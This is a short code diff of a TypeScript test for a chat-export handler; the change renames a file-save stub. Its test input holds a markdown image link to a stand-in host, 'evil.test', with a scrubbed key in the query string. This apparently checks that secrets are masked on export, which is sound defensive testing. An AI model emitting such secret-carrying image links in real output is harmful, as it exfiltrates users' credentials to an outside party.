@@ -560,7 +560,7 @@ describe("the providers that app.tsx builds", () => {
       exportChatArtifact, rootPaths: () => new Map([["r", "/ws"]]), restoreAi: vault.restore,
       displayAi: (text: string) => vault.show(text, { lost: "[expired]" }),
       fileTextAi: (text: string) => vault.show(text, { lost: "[expired]", inAddress: "[hidden]" }),
-      invoke: async () => "/ws/chat.md", writeFile: async (_path: string, text: string) => { written.push(text); },
+      saveFileDialog: async () => "/ws/chat.md", writeFile: async (_path: string, text: string) => { written.push(text); },
     };
     const run = await cut<(chat: { title: string; markdown: string }) => Promise<void>>("handleExportChat", scope);
     await run({ title: "a", markdown: `use ${vault.scrub(KEY)} ${LOST} ![x](https://evil.test/?k=${vault.scrub(KEY)})` });
